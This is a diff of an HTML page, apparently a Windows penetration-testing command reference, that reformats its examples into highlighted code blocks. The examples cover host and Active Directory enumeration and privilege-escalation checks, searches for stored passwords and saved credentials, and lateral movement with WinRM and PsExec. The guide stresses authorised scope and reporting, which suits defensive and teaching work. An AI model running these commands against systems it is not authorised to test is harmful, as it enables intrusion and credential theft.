@@ -2694,14 +2694,18 @@ exactly what the blue team needs to see.</p>
 <ul>
 <li><strong>What it does:</strong> Shows your username, group memberships, security identifier (SID), and privileges.</li>
 <li><strong>Use case:</strong> First command after getting a shell: "Who am I and what can I do?"</li>
-<li><strong>Example:</strong> <code>whoami /all</code></li>
+<li><strong>Example:</strong>
+  <div class="highlight"><pre><span></span><code><span class="n">whoami</span> <span class="p">/</span><span class="n">all</span>
+</code></pre></div></li>
 <li><strong>Explain:</strong> Look for groups like <code>BUILTIN\Administrators</code> and privileges like <code>SeImpersonatePrivilege</code>
   (a common escalation path). <code>Mandatory Label\High Mandatory Level</code> means an elevated process.</li>
 </ul>
 <h3 id="whoami-priv"><code>whoami /priv</code><a class="headerlink" href="#whoami-priv" title="Permanent link">&para;</a></h3>
 <ul>
 <li><strong>What it does:</strong> Lists only the privileges your token holds, and whether each is enabled.</li>
-<li><strong>Example:</strong> <code>whoami /priv</code></li>
+<li><strong>Example:</strong>
+  <div class="highlight"><pre><span></span><code><span class="n">whoami</span> <span class="p">/</span><span class="n">priv</span>
+</code></pre></div></li>
 <li><strong>Explain:</strong> <code>SeDebugPrivilege</code>, <code>SeBackupPrivilege</code>, <code>SeImpersonatePrivilege</code>, and <code>SeAssignPrimaryTokenPrivilege</code>
   are high-impact if enabled. Report them as findings.</li>
 </ul>
@@ -2709,13 +2713,17 @@ exactly what the blue team needs to see.</p>
 <ul>
 <li><strong>What it does:</strong> OS version, build number, install date, hotfixes (patches), domain, and network cards.</li>
 <li><strong>Use case:</strong> Match the OS build to known missing patches (for example with <code>Windows-Exploit-Suggester</code>).</li>
-<li><strong>Example:</strong> <code>systeminfo | findstr /B /C:"OS Name" /C:"OS Version" /C:"Domain" /C:"Hotfix"</code></li>
+<li><strong>Example:</strong>
+  <div class="highlight"><pre><span></span><code><span class="n">systeminfo</span> <span class="p">|</span> <span class="n">findstr</span> <span class="p">/</span><span class="n">B</span> <span class="p">/</span><span class="n">C</span><span class="p">:</span><span class="s2">"OS Name"</span> <span class="p">/</span><span class="n">C</span><span class="p">:</span><span class="s2">"OS Version"</span> <span class="p">/</span><span class="n">C</span><span class="p">:</span><span class="s2">"Domain"</span> <span class="p">/</span><span class="n">C</span><span class="p">:</span><span class="s2">"Hotfix"</span>
+</code></pre></div></li>
 <li><strong>Explain:</strong> <code>findstr /B</code> = match at line start, <code>/C:</code> = literal text to match. Filters the output.</li>
 </ul>
 <h3 id="hostname-and-echo-userdomain"><code>hostname</code> and <code>echo %USERDOMAIN%</code><a class="headerlink" href="#hostname-and-echo-userdomain" title="Permanent link">&para;</a></h3>
 <ul>
 <li><strong>What it does:</strong> Shows machine name and the domain (or workgroup) it belongs to.</li>
-<li><strong>Example:</strong> <code>echo %COMPUTERNAME% %USERDOMAIN%</code></li>
+<li><strong>Example:</strong>
+  <div class="highlight"><pre><span></span><code><span class="nb">echo </span><span class="k">%</span><span class="n">COMPUTERNAME</span><span class="p">%</span> <span class="k">%</span><span class="n">USERDOMAIN</span><span class="p">%</span>
+</code></pre></div></li>
 <li><strong>Explain:</strong> If <code>USERDOMAIN</code> is not the computer name, the host is domain-joined - AD recon is possible.</li>
 </ul>
 <hr />
@@ -2723,31 +2731,42 @@ exactly what the blue team needs to see.</p>
 <h3 id="net-user"><code>net user</code><a class="headerlink" href="#net-user" title="Permanent link">&para;</a></h3>
 <ul>
 <li><strong>What it does:</strong> Lists local user accounts.</li>
-<li><strong>Example:</strong> <code>net user</code></li>
+<li><strong>Example:</strong>
+  <div class="highlight"><pre><span></span><code><span class="n">net</span> <span class="n">user</span>
+</code></pre></div></li>
 <li><strong>Explain:</strong> Look for enabled accounts you did not expect, or old service accounts.</li>
 </ul>
 <h3 id="net-user-name-domain"><code>net user &lt;name&gt; /domain</code><a class="headerlink" href="#net-user-name-domain" title="Permanent link">&para;</a></h3>
 <ul>
 <li><strong>What it does:</strong> Shows details of a domain account (password policy, last logon, group memberships).</li>
-<li><strong>Example:</strong> <code>net user svc_backup /domain</code></li>
+<li><strong>Example:</strong>
+  <div class="highlight"><pre><span></span><code><span class="n">net</span> <span class="n">user</span> <span class="n">svc_backup</span> <span class="p">/</span><span class="n">domain</span>
+</code></pre></div></li>
 <li><strong>Explain:</strong> Useful to see if a service account has a password that never expires.</li>
 </ul>
 <h3 id="net-localgroup-administrators"><code>net localgroup administrators</code><a class="headerlink" href="#net-localgroup-administrators" title="Permanent link">&para;</a></h3>
 <ul>
 <li><strong>What it does:</strong> Lists members of the local Administrators group.</li>
 <li><strong>Use case:</strong> Finding over-privileged users is a standard finding.</li>
-<li><strong>Example:</strong> <code>net localgroup administrators</code></li>
+<li><strong>Example:</strong>
+  <div class="highlight"><pre><span></span><code><span class="n">net</span> <span class="n">localgroup</span> <span class="n">administrators</span>
+</code></pre></div></li>
 <li><strong>Explain:</strong> Anyone unexpected here is a risk. Report it.</li>
 </ul>
 <h3 id="net-group-domain-admins-domain"><code>net group "Domain Admins" /domain</code><a class="headerlink" href="#net-group-domain-admins-domain" title="Permanent link">&para;</a></h3>
 <ul>
 <li><strong>What it does:</strong> Lists Domain Admins (the highest AD privilege group).</li>
-<li><strong>Example:</strong> <code>net group "Domain Admins" /domain</code></li>
+<li><strong>Example:</strong>
+  <div class="highlight"><pre><span></span><code><span class="n">net</span> <span class="nb">group </span><span class="s2">"Domain Admins"</span> <span class="p">/</span><span class="n">domain</span>
+</code></pre></div></li>
 <li><strong>Explain:</strong> Quotes are needed because the group name has a space.</li>
 </ul>
 <h3 id="powershell-local-users-and-group-members">PowerShell: local users and group members<a class="headerlink" href="#powershell-local-users-and-group-members" title="Permanent link">&para;</a></h3>
 <ul>
-<li><strong>Example:</strong> <code>Get-LocalUser | Select Name, Enabled, LastLogon</code> and <code>Get-LocalGroupMember -Group "Administrators"</code></li>
+<li><strong>Example:</strong>
+  <div class="highlight"><pre><span></span><code><span class="nb">Get-LocalUser</span> <span class="p">|</span> <span class="nb">Select </span><span class="n">Name</span><span class="p">,</span> <span class="n">Enabled</span><span class="p">,</span> <span class="n">LastLogon</span>
+<span class="nb">Get-LocalGroupMember</span> <span class="n">-Group</span> <span class="s2">"Administrators"</span>
+</code></pre></div></li>
 <li><strong>Explain:</strong> <code>Select</code> picks columns. <code>LastLogon</code> shows if an account is actually used.</li>
 </ul>
 <hr />
@@ -2755,30 +2774,41 @@ exactly what the blue team needs to see.</p>
 <h3 id="ipconfig-all"><code>ipconfig /all</code><a class="headerlink" href="#ipconfig-all" title="Permanent link">&para;</a></h3>
 <ul>
 <li><strong>What it does:</strong> Full network configuration: IPs, gateways, DNS servers, DHCP.</li>
-<li><strong>Example:</strong> <code>ipconfig /all</code></li>
+<li><strong>Example:</strong>
+  <div class="highlight"><pre><span></span><code><span class="n">ipconfig</span> <span class="p">/</span><span class="n">all</span>
+</code></pre></div></li>
 <li><strong>Explain:</strong> Multiple network cards (dual-homed hosts) can reach other networks. These are pivot points.</li>
 </ul>
 <h3 id="route-print"><code>route print</code><a class="headerlink" href="#route-print" title="Permanent link">&para;</a></h3>
 <ul>
 <li><strong>What it does:</strong> Shows the routing table.</li>
-<li><strong>Example:</strong> <code>route print</code></li>
+<li><strong>Example:</strong>
+  <div class="highlight"><pre><span></span><code><span class="n">route</span> <span class="n">print</span>
+</code></pre></div></li>
 <li><strong>Explain:</strong> Routes to internal ranges (e.g. <code>10.10.0.0</code>) show networks the box can reach.</li>
 </ul>
 <h3 id="netstat-ano"><code>netstat -ano</code><a class="headerlink" href="#netstat-ano" title="Permanent link">&para;</a></h3>
 <ul>
 <li><strong>What it does:</strong> Connections and listening ports with PIDs.</li>
-<li><strong>Example:</strong> <code>netstat -ano | findstr LISTENING</code></li>
+<li><strong>Example:</strong>
+  <div class="highlight"><pre><span></span><code><span class="n">netstat</span> <span class="n">-ano</span> <span class="p">|</span> <span class="n">findstr</span> <span class="n">LISTENING</span>
+</code></pre></div></li>
 <li><strong>Explain:</strong> Services listening only on 127.0.0.1 are reachable locally - often a pivot target.</li>
 </ul>
 <h3 id="arp-a"><code>arp -a</code><a class="headerlink" href="#arp-a" title="Permanent link">&para;</a></h3>
 <ul>
 <li><strong>What it does:</strong> Devices recently seen on the local network.</li>
-<li><strong>Example:</strong> <code>arp -a</code></li>
+<li><strong>Example:</strong>
+  <div class="highlight"><pre><span></span><code><span class="n">arp</span> <span class="n">-a</span>
+</code></pre></div></li>
 <li><strong>Explain:</strong> Lists neighbours that may be other targets in scope.</li>
 </ul>
 <h3 id="shares-net-view-and-get-smbshare">Shares: <code>net view</code> and <code>Get-SmbShare</code><a class="headerlink" href="#shares-net-view-and-get-smbshare" title="Permanent link">&para;</a></h3>
 <ul>
-<li><strong>Example:</strong> <code>net view \\10.0.0.15</code> and <code>Get-SmbShare</code></li>
+<li><strong>Example:</strong>
+  <div class="highlight"><pre><span></span><code><span class="n">net</span> <span class="n">view</span> <span class="p">\\</span><span class="n">10</span><span class="p">.</span><span class="n">0</span><span class="p">.</span><span class="n">0</span><span class="p">.</span><span class="n">15</span>
+<span class="nb">Get-SmbShare</span>
+</code></pre></div></li>
 <li><strong>Explain:</strong> Lists shared folders. Look for <code>C$</code>, <code>ADMIN$</code> (admin only) and custom shares that
   are readable by "Everyone".</li>
 </ul>
@@ -2787,23 +2817,31 @@ exactly what the blue team needs to see.</p>
 <h3 id="tasklist-svc"><code>tasklist /svc</code><a class="headerlink" href="#tasklist-svc" title="Permanent link">&para;</a></h3>
 <ul>
 <li><strong>What it does:</strong> Running processes and the services hosted in each process.</li>
-<li><strong>Example:</strong> <code>tasklist /svc</code></li>
+<li><strong>Example:</strong>
+  <div class="highlight"><pre><span></span><code><span class="n">tasklist</span> <span class="p">/</span><span class="n">svc</span>
+</code></pre></div></li>
 <li><strong>Explain:</strong> <code>svchost.exe</code> entries list the services inside it, so you can map services to processes.</li>
 </ul>
 <h3 id="get-process-and-owner"><code>Get-Process</code> and owner<a class="headerlink" href="#get-process-and-owner" title="Permanent link">&para;</a></h3>
 <ul>
-<li><strong>Example:</strong> <code>Get-CimInstance Win32_Process | Select Name, ProcessId, CommandLine</code></li>
+<li><strong>Example:</strong>
+  <div class="highlight"><pre><span></span><code><span class="nb">Get-CimInstance</span> <span class="n">Win32_Process</span> <span class="p">|</span> <span class="nb">Select </span><span class="n">Name</span><span class="p">,</span> <span class="n">ProcessId</span><span class="p">,</span> <span class="n">CommandLine</span>
+</code></pre></div></li>
 <li><strong>Explain:</strong> <code>CommandLine</code> often reveals passwords or script paths passed on the command line.</li>
 </ul>
 <h3 id="services-with-unquoted-paths-privilege-escalation-check">Services with unquoted paths (privilege escalation check)<a class="headerlink" href="#services-with-unquoted-paths-privilege-escalation-check" title="Permanent link">&para;</a></h3>
 <ul>
-<li><strong>Example:</strong> <code>Get-CimInstance Win32_Service | Where-Object { $_.PathName -match ' ' -and $_.PathName -notmatch '^"' -and $_.PathName -notmatch '^C:\\Windows' } | Select-Object Name, PathName</code></li>
+<li><strong>Example:</strong>
+  <div class="highlight"><pre><span></span><code><span class="nb">Get-CimInstance</span> <span class="n">Win32_Service</span> <span class="p">|</span> <span class="nb">Where-Object</span> <span class="p">{</span> <span class="nv">$_</span><span class="p">.</span><span class="n">PathName</span> <span class="o">-match</span> <span class="s1">' '</span> <span class="o">-and</span> <span class="nv">$_</span><span class="p">.</span><span class="n">PathName</span> <span class="o">-notmatch</span> <span class="s1">'^"'</span> <span class="o">-and</span> <span class="nv">$_</span><span class="p">.</span><span class="n">PathName</span> <span class="o">-notmatch</span> <span class="s1">'^C:\\Windows'</span> <span class="p">}</span> <span class="p">|</span> <span class="nb">Select-Object</span> <span class="n">Name</span><span class="p">,</span> <span class="n">PathName</span>
+</code></pre></div></li>
 <li><strong>Explain:</strong> Services whose path has spaces and no quotes can sometimes be hijacked if a
   folder in the path is writable. Report the path and the permissions (<code>icacls "C:\path"</code>).</li>
 </ul>
 <h3 id="writable-service-binaries">Writable service binaries<a class="headerlink" href="#writable-service-binaries" title="Permanent link">&para;</a></h3>
 <ul>
-<li><strong>Example:</strong> <code>icacls "C:\Program Files\VulnApp\service.exe"</code></li>
+<li><strong>Example:</strong>
+  <div class="highlight"><pre><span></span><code><span class="n">icacls</span> <span class="s2">"C:\Program Files\VulnApp\service.exe"</span>
+</code></pre></div></li>
 <li><strong>Explain:</strong> <code>(F)</code> = full control, <code>(M)</code> = modify. If <code>Users</code> or <code>Everyone</code> has <code>(M)</code> or <code>(F)</code>, the
   service is a serious finding.</li>
 </ul>
@@ -2812,7 +2850,9 @@ exactly what the blue team needs to see.</p>
 <h3 id="schtasks-query-fo-list-v"><code>schtasks /query /fo LIST /v</code><a class="headerlink" href="#schtasks-query-fo-list-v" title="Permanent link">&para;</a></h3>
 <ul>
 <li><strong>What it does:</strong> Lists all scheduled tasks with run-as user and command.</li>
-<li><strong>Example:</strong> <code>schtasks /query /fo LIST /v | findstr /i "TaskName Run As User Task To Run"</code></li>
+<li><strong>Example:</strong>
+  <div class="highlight"><pre><span></span><code><span class="n">schtasks</span> <span class="p">/</span><span class="n">query</span> <span class="p">/</span><span class="n">fo</span> <span class="n">LIST</span> <span class="p">/</span><span class="n">v</span> <span class="p">|</span> <span class="n">findstr</span> <span class="p">/</span><span class="n">i</span> <span class="s2">"TaskName Run As User Task To Run"</span>
+</code></pre></div></li>
 <li><strong>Explain:</strong> Tasks that run as SYSTEM with a writable script are an escalation path.</li>
 </ul>
 <h3 id="alwaysinstallelevated-check-misconfiguration">AlwaysInstallElevated check (misconfiguration)<a class="headerlink" href="#alwaysinstallelevated-check-misconfiguration" title="Permanent link">&para;</a></h3>
@@ -2823,13 +2863,17 @@ exactly what the blue team needs to see.</p>
 </ul>
 <h3 id="stored-credentials-read-only-check">Stored credentials (read-only check)<a class="headerlink" href="#stored-credentials-read-only-check" title="Permanent link">&para;</a></h3>
 <ul>
-<li><strong>Example:</strong> <code>cmdkey /list</code></li>
+<li><strong>Example:</strong>
+  <div class="highlight"><pre><span></span><code><span class="n">cmdkey</span> <span class="p">/</span><span class="n">list</span>
+</code></pre></div></li>
 <li><strong>Explain:</strong> Shows saved credentials for the current user. Report if saved domain admin creds exist.
   Do not record actual passwords in reports; redact them.</li>
 </ul>
 <h3 id="search-for-files-with-passwords">Search for files with passwords<a class="headerlink" href="#search-for-files-with-passwords" title="Permanent link">&para;</a></h3>
 <ul>
-<li><strong>Example:</strong> <code>findstr /si password *.txt *.xml *.config *.ini</code></li>
+<li><strong>Example:</strong>
+  <div class="highlight"><pre><span></span><code><span class="n">findstr</span> <span class="p">/</span><span class="nb">si </span><span class="n">password</span> <span class="p">*.</span><span class="n">txt</span> <span class="p">*.</span><span class="n">xml</span> <span class="p">*.</span><span class="n">config</span> <span class="p">*.</span><span class="n">ini</span>
+</code></pre></div></li>
 <li><strong>Explain:</strong> <code>/s</code> recurse subfolders, <code>/i</code> ignore case. Common source of leaked credentials in
   config files, scripts, and unattend files.</li>
 </ul>
@@ -2837,19 +2881,26 @@ exactly what the blue team needs to see.</p>
 <ul>
 <li><strong>What it does:</strong> Lists Windows services known to the Service Control Manager and their current state.</li>
 <li><strong>Use case:</strong> Quick service inventory on older hosts or in a restricted shell where PowerShell cmdlets aren't available.</li>
-<li><strong>Example:</strong> <code>sc query state= all | findstr /i "SERVICE_NAME STATE"</code></li>
+<li><strong>Example:</strong>
+  <div class="highlight"><pre><span></span><code><span class="nb">sc </span><span class="n">query</span> <span class="n">state</span><span class="p">=</span> <span class="n">all</span> <span class="p">|</span> <span class="n">findstr</span> <span class="p">/</span><span class="n">i</span> <span class="s2">"SERVICE_NAME STATE"</span>
+</code></pre></div></li>
 <li><strong>Explain:</strong> <code>state= all</code> (note the space after <code>=</code>, required by <code>sc.exe</code> syntax) includes stopped services too. Cross-check against <code>Get-CimInstance Win32_Service</code> (Section 4).</li>
 </ul>
 <h3 id="get-scheduledtask-powershell-native-task-listing"><code>Get-ScheduledTask</code> (PowerShell-native task listing)<a class="headerlink" href="#get-scheduledtask-powershell-native-task-listing" title="Permanent link">&para;</a></h3>
 <ul>
 <li><strong>What it does:</strong> Lists scheduled tasks as objects, including disabled ones if you drop the filter.</li>
-<li><strong>Example:</strong> <code>Get-ScheduledTask | Where-Object {$_.State -ne 'Disabled'} | Select-Object TaskName, TaskPath, State</code></li>
+<li><strong>Example:</strong>
+  <div class="highlight"><pre><span></span><code><span class="nb">Get-ScheduledTask</span> <span class="p">|</span> <span class="nb">Where-Object</span> <span class="p">{</span><span class="nv">$_</span><span class="p">.</span><span class="n">State</span> <span class="o">-ne</span> <span class="s1">'Disabled'</span><span class="p">}</span> <span class="p">|</span> <span class="nb">Select-Object</span> <span class="n">TaskName</span><span class="p">,</span> <span class="n">TaskPath</span><span class="p">,</span> <span class="n">State</span>
+</code></pre></div></li>
 <li><strong>Explain:</strong> Pair with <code>Get-ScheduledTaskInfo -TaskName &lt;name&gt;</code> for last/next run time, or expand <code>(Get-ScheduledTask -TaskName &lt;name&gt;).Actions.Execute</code> to see what the task actually runs.</li>
 </ul>
 <h3 id="registry-autorun-keys-run-runonce">Registry autorun keys (Run / RunOnce)<a class="headerlink" href="#registry-autorun-keys-run-runonce" title="Permanent link">&para;</a></h3>
 <ul>
 <li><strong>What it does:</strong> Lists programs configured to start automatically at logon, for both the machine and the current user.</li>
-<li><strong>Example:</strong> <code>reg query "HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Run"</code> and <code>reg query "HKCU\SOFTWARE\Microsoft\Windows\CurrentVersion\RunOnce"</code></li>
+<li><strong>Example:</strong>
+  <div class="highlight"><pre><span></span><code><span class="n">reg</span> <span class="n">query</span> <span class="s2">"HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Run"</span>
+<span class="n">reg</span> <span class="n">query</span> <span class="s2">"HKCU\SOFTWARE\Microsoft\Windows\CurrentVersion\RunOnce"</span>
+</code></pre></div></li>
 <li><strong>Explain:</strong> A Run key entry pointing at a path you can also write to is a persistence/escalation opportunity (same idea as the unquoted-service-path check above). Report the exact key, value name, and target path.</li>
 </ul>
 <hr />
@@ -2857,22 +2908,30 @@ exactly what the blue team needs to see.</p>
 <h3 id="nltest-dclistcorplocal"><code>nltest /dclist:corp.local</code><a class="headerlink" href="#nltest-dclistcorplocal" title="Permanent link">&para;</a></h3>
 <ul>
 <li><strong>What it does:</strong> Lists the domain controllers for a domain.</li>
-<li><strong>Example:</strong> <code>nltest /dclist:corp.local</code></li>
+<li><strong>Example:</strong>
+  <div class="highlight"><pre><span></span><code><span class="n">nltest</span> <span class="p">/</span><span class="n">dclist</span><span class="p">:</span><span class="n">corp</span><span class="p">.</span><span class="n">local</span>
+</code></pre></div></li>
 <li><strong>Explain:</strong> Domain controllers are the most sensitive hosts. Map them first.</li>
 </ul>
 <h3 id="nltest-domain_trusts"><code>nltest /domain_trusts</code><a class="headerlink" href="#nltest-domain_trusts" title="Permanent link">&para;</a></h3>
 <ul>
-<li><strong>Example:</strong> <code>nltest /domain_trusts</code></li>
+<li><strong>Example:</strong>
+  <div class="highlight"><pre><span></span><code><span class="n">nltest</span> <span class="p">/</span><span class="n">domain_trusts</span>
+</code></pre></div></li>
 <li><strong>Explain:</strong> Lists trust relationships to other domains. Trusts can be an escalation path.</li>
 </ul>
 <h3 id="powershell-ad-module-rsat-windows-server">PowerShell AD module (RSAT / Windows Server)<a class="headerlink" href="#powershell-ad-module-rsat-windows-server" title="Permanent link">&para;</a></h3>
 <ul>
-<li><strong>Example:</strong> <code>Get-ADUser -Filter * -Properties PasswordNeverExpires, LastLogonDate | Select Name, PasswordNeverExpires, LastLogonDate</code></li>
+<li><strong>Example:</strong>
+  <div class="highlight"><pre><span></span><code><span class="nb">Get-ADUser</span> <span class="n">-Filter</span> <span class="p">*</span> <span class="n">-Properties</span> <span class="n">PasswordNeverExpires</span><span class="p">,</span> <span class="n">LastLogonDate</span> <span class="p">|</span> <span class="nb">Select </span><span class="n">Name</span><span class="p">,</span> <span class="n">PasswordNeverExpires</span><span class="p">,</span> <span class="n">LastLogonDate</span>
+</code></pre></div></li>
 <li><strong>Explain:</strong> Lists domain users, with a flag for passwords that never expire and last logon time.</li>
 </ul>
 <h3 id="kerberoasting-candidates-spn-accounts-read-only-listing">Kerberoasting candidates (SPN accounts) - read-only listing<a class="headerlink" href="#kerberoasting-candidates-spn-accounts-read-only-listing" title="Permanent link">&para;</a></h3>
 <ul>
-<li><strong>Example:</strong> <code>Get-ADUser -Filter {ServicePrincipalName -ne "$null"} -Properties ServicePrincipalName | Select Name, ServicePrincipalName</code></li>
+<li><strong>Example:</strong>
+  <div class="highlight"><pre><span></span><code><span class="nb">Get-ADUser</span> <span class="n">-Filter</span> <span class="p">{</span><span class="n">ServicePrincipalName</span> <span class="o">-ne</span> <span class="s2">"$null"</span><span class="p">}</span> <span class="n">-Properties</span> <span class="n">ServicePrincipalName</span> <span class="p">|</span> <span class="nb">Select </span><span class="n">Name</span><span class="p">,</span> <span class="n">ServicePrincipalName</span>
+</code></pre></div></li>
 <li><strong>Explain:</strong> Accounts with an SPN are service accounts. Weak passwords on them are a common AD finding.
   Report the risk; do not request or crack tickets outside your approved scope.</li>
 </ul>
@@ -2881,32 +2940,43 @@ exactly what the blue team needs to see.</p>
 <li><strong>What it does:</strong> Collects AD relationships with a collector (for example SharpHound) and shows
   shortest attack paths to Domain Admin on a graph.</li>
 <li><strong>Use case:</strong> Blue and red teams both use it to find excessive permissions.</li>
-<li><strong>Example:</strong> <code>SharpHound.exe -c All --zipfilename lab-bh.zip</code></li>
+<li><strong>Example:</strong>
+  <div class="highlight"><pre><span></span><code><span class="n">SharpHound</span><span class="p">.</span><span class="n">exe</span> <span class="n">-c</span> <span class="n">All</span> <span class="p">-</span><span class="n">-zipfilename</span> <span class="n">lab-bh</span><span class="p">.</span><span class="n">zip</span>
+</code></pre></div></li>
 <li><strong>Explain:</strong> <code>-c All</code> collects all data types. Collection itself is noisy and logged; run only with
   approval.</li>
 </ul>
 <h3 id="net-group-name-domain-any-named-domain-group"><code>net group "&lt;name&gt;" /domain</code> (any named domain group)<a class="headerlink" href="#net-group-name-domain-any-named-domain-group" title="Permanent link">&para;</a></h3>
 <ul>
 <li><strong>What it does:</strong> Lists members of any domain group, not just the well-known ones like Domain Admins.</li>
-<li><strong>Example:</strong> <code>net group "Help Desk" /domain</code></li>
+<li><strong>Example:</strong>
+  <div class="highlight"><pre><span></span><code><span class="n">net</span> <span class="nb">group </span><span class="s2">"Help Desk"</span> <span class="p">/</span><span class="n">domain</span>
+</code></pre></div></li>
 <li><strong>Explain:</strong> Groups with delegated rights (password reset, workstation join, GPO edit) are often over-permissioned and rarely reviewed. Map every group with special rights, not just the obvious ones.</li>
 </ul>
 <h3 id="dsquery-built-into-ad-dsad-lds-admin-tools"><code>dsquery</code> (built into AD DS/AD LDS admin tools)<a class="headerlink" href="#dsquery-built-into-ad-dsad-lds-admin-tools" title="Permanent link">&para;</a></h3>
 <ul>
 <li><strong>What it does:</strong> Runs a raw LDAP-style search against Active Directory from the command line.</li>
-<li><strong>Example:</strong> <code>dsquery user -name "svc_*" -limit 50</code> and <code>dsquery computer -inactive 8</code></li>
+<li><strong>Example:</strong>
+  <div class="highlight"><pre><span></span><code><span class="n">dsquery</span> <span class="n">user</span> <span class="n">-name</span> <span class="s2">"svc_*"</span> <span class="n">-limit</span> <span class="n">50</span>
+<span class="n">dsquery</span> <span class="n">computer</span> <span class="n">-inactive</span> <span class="n">8</span>
+</code></pre></div></li>
 <li><strong>Explain:</strong> <code>-inactive 8</code> finds computer accounts that haven't changed their password in 8 weeks — often decommissioned or forgotten machines, and easy targets because nobody is watching them.</li>
 </ul>
 <h3 id="get-adcomputer-rsat"><code>Get-ADComputer</code> (RSAT)<a class="headerlink" href="#get-adcomputer-rsat" title="Permanent link">&para;</a></h3>
 <ul>
 <li><strong>What it does:</strong> Lists domain-joined computer objects and their attributes.</li>
-<li><strong>Example:</strong> <code>Get-ADComputer -Filter {OperatingSystem -like "*Server*"} -Properties OperatingSystem, LastLogonDate | Select Name, OperatingSystem, LastLogonDate</code></li>
+<li><strong>Example:</strong>
+  <div class="highlight"><pre><span></span><code><span class="nb">Get-ADComputer</span> <span class="n">-Filter</span> <span class="p">{</span><span class="n">OperatingSystem</span> <span class="o">-like</span> <span class="s2">"*Server*"</span><span class="p">}</span> <span class="n">-Properties</span> <span class="n">OperatingSystem</span><span class="p">,</span> <span class="n">LastLogonDate</span> <span class="p">|</span> <span class="nb">Select </span><span class="n">Name</span><span class="p">,</span> <span class="n">OperatingSystem</span><span class="p">,</span> <span class="n">LastLogonDate</span>
+</code></pre></div></li>
 <li><strong>Explain:</strong> Builds a server inventory and surfaces stale machines (old <code>LastLogonDate</code>) that may be unpatched or no longer monitored.</li>
 </ul>
 <h3 id="get-adgroupmember-rsat"><code>Get-ADGroupMember</code> (RSAT)<a class="headerlink" href="#get-adgroupmember-rsat" title="Permanent link">&para;</a></h3>
 <ul>
 <li><strong>What it does:</strong> Lists members of a specific AD group, optionally expanding nested groups.</li>
-<li><strong>Example:</strong> <code>Get-ADGroupMember -Identity "Domain Admins" -Recursive | Select Name, SamAccountName</code></li>
+<li><strong>Example:</strong>
+  <div class="highlight"><pre><span></span><code><span class="nb">Get-ADGroupMember</span> <span class="n">-Identity</span> <span class="s2">"Domain Admins"</span> <span class="n">-Recursive</span> <span class="p">|</span> <span class="nb">Select </span><span class="n">Name</span><span class="p">,</span> <span class="n">SamAccountName</span>
+</code></pre></div></li>
 <li><strong>Explain:</strong> <code>-Recursive</code> expands nested group membership to show every actual member, not just direct ones. Compare the resulting count against what the client expects that group to contain.</li>
 </ul>
 <h3 id="powerview-style-enumeration-concept-not-a-run-this-now-tool">PowerView-style enumeration (concept, not a run-this-now tool)<a class="headerlink" href="#powerview-style-enumeration-concept-not-a-run-this-now-tool" title="Permanent link">&para;</a></h3>
@@ -2919,37 +2989,50 @@ exactly what the blue team needs to see.</p>
 <h2 id="7-remote-access-and-lateral-movement-lab-only-unless-authorized">7. Remote access and lateral movement (LAB ONLY unless authorized)<a class="headerlink" href="#7-remote-access-and-lateral-movement-lab-only-unless-authorized" title="Permanent link">&para;</a></h2>
 <h3 id="winrm-powershell-remoting">WinRM / PowerShell remoting<a class="headerlink" href="#winrm-powershell-remoting" title="Permanent link">&para;</a></h3>
 <ul>
-<li><strong>Example:</strong> <code>Enter-PSSession -ComputerName WS01</code></li>
+<li><strong>Example:</strong>
+  <div class="highlight"><pre><span></span><code><span class="nb">Enter-PSSession</span> <span class="n">-ComputerName</span> <span class="n">WS01</span>
+</code></pre></div></li>
 <li><strong>Explain:</strong> Opens a remote PowerShell session. Requires WinRM enabled and permission. Blue team can
   detect it by Event ID 4648 and WinRM logs.</li>
 </ul>
 <h3 id="remote-desktop-rdp-check">Remote Desktop (RDP) check<a class="headerlink" href="#remote-desktop-rdp-check" title="Permanent link">&para;</a></h3>
 <ul>
-<li><strong>Example:</strong> <code>Test-NetConnection -ComputerName 10.0.0.20 -Port 3389</code></li>
+<li><strong>Example:</strong>
+  <div class="highlight"><pre><span></span><code><span class="nb">Test-NetConnection</span> <span class="n">-ComputerName</span> <span class="n">10</span><span class="p">.</span><span class="n">0</span><span class="p">.</span><span class="n">0</span><span class="p">.</span><span class="n">20</span> <span class="n">-Port</span> <span class="n">3389</span>
+</code></pre></div></li>
 <li><strong>Explain:</strong> Confirms RDP is reachable. Exposed RDP to the internet is a high-severity finding.</li>
 </ul>
 <h3 id="psexec-sysinternals-lab-only">PsExec (Sysinternals, LAB ONLY)<a class="headerlink" href="#psexec-sysinternals-lab-only" title="Permanent link">&para;</a></h3>
 <ul>
-<li><strong>Example:</strong> <code>PsExec64.exe \\WS01 -u lab\labadmin -p ******** cmd</code></li>
+<li><strong>Example:</strong>
+  <div class="highlight"><pre><span></span><code><span class="n">PsExec64</span><span class="p">.</span><span class="n">exe</span> <span class="p">\\</span><span class="n">WS01</span> <span class="n">-u</span> <span class="n">lab</span><span class="p">\</span><span class="n">labadmin</span> <span class="n">-p</span> <span class="p">********</span> <span class="n">cmd</span>
+</code></pre></div></li>
 <li><strong>Explain:</strong> Runs a command on a remote host over SMB. Very noisy; service creation is logged (Event ID 7045).
   Use only in labs. Never type real passwords into a command you will save in notes.</li>
 </ul>
 <h3 id="invoke-command-fan-out-to-multiple-remote-hosts"><code>Invoke-Command</code> (fan out to multiple remote hosts)<a class="headerlink" href="#invoke-command-fan-out-to-multiple-remote-hosts" title="Permanent link">&para;</a></h3>
 <ul>
 <li><strong>What it does:</strong> Runs a script block on one or more remote computers over WinRM, non-interactively.</li>
-<li><strong>Example:</strong> <code>Invoke-Command -ComputerName WS01,WS02 -ScriptBlock { whoami; hostname }</code></li>
+<li><strong>Example:</strong>
+  <div class="highlight"><pre><span></span><code><span class="nb">Invoke-Command</span> <span class="n">-ComputerName</span> <span class="n">WS01</span><span class="p">,</span><span class="n">WS02</span> <span class="n">-ScriptBlock</span> <span class="p">{</span> <span class="n">whoami</span><span class="p">;</span> <span class="n">hostname</span> <span class="p">}</span>
+</code></pre></div></li>
 <li><strong>Explain:</strong> Unlike <code>Enter-PSSession</code> (interactive, one host at a time), <code>Invoke-Command</code> is scriptable and can target many hosts in one call. Both require WinRM reachability and valid credentials, and both are logged on the target.</li>
 </ul>
 <h3 id="winrm-port-reconnaissance">WinRM port reconnaissance<a class="headerlink" href="#winrm-port-reconnaissance" title="Permanent link">&para;</a></h3>
 <ul>
 <li><strong>What it does:</strong> Confirms whether WinRM (used by PowerShell remoting) is reachable before attempting a session.</li>
